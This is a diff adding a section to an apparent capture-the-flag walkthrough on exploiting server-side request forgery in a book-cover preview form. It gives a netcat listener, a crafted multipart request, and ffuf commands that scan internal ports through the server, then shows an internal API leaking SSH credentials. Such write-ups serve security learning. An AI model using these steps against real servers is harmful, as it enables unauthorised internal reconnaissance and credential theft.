@@ -372,3 +372,49 @@ out=
 view=
 dir=
 ```
+
+---
+
+## Cover-preview SSRF with a returned file path
+
+The observed book submission form accepted a URL for a cover image. Entering the URL alone did not fetch it; pressing **Preview** sent `POST /upload-cover`. A listener then received a `GET` from the server, confirming the server-side fetch.
+
+```bash
+nc -nlvp 80
+# GET /testbook.txt HTTP/1.1
+# User-Agent: python-requests/2.25.1
+```
+
+The preview response returned a path. A default image path was the baseline when the fetch did not return useful content. Save the multipart preview request from Burp to `request.txt`, replace the port in its `bookurl` field with `FUZZ`, and compare response sizes with `ffuf`:
+
+```http
+POST /upload-cover HTTP/1.1
+Host: TARGET
+Content-Type: multipart/form-data; boundary=BOUNDARY
+
+--BOUNDARY
+Content-Disposition: form-data; name="bookurl"
+
+http://127.0.0.1:FUZZ/
+--BOUNDARY
+Content-Disposition: form-data; name="bookfile"; filename=""
+Content-Type: application/octet-stream
+
+--BOUNDARY--
+```
+
+```bash
+seq 80 10000 > ports.txt
+ffuf -request-proto http -request request.txt -w ports.txt:FUZZ -v -ac
+```
+
+The observed outlier was port `5000`. Requesting that port through `bookurl` exposed the internal API's JSON index. The index listed metadata routes; the authors welcome-message route exposed a credential that authenticated over SSH.
+
+```text
+[Status: 200, Size: 51]
+FUZZ: 5000
+"endpoint":"/api/latest/metadata/messages/authors"
+"template_mail_message":"... Username: USER ... Password: PASSWORD ..."
+```
+
+Submit `http://127.0.0.1:5000/api/latest/metadata/messages/authors` as the next `bookurl` and inspect the returned content.
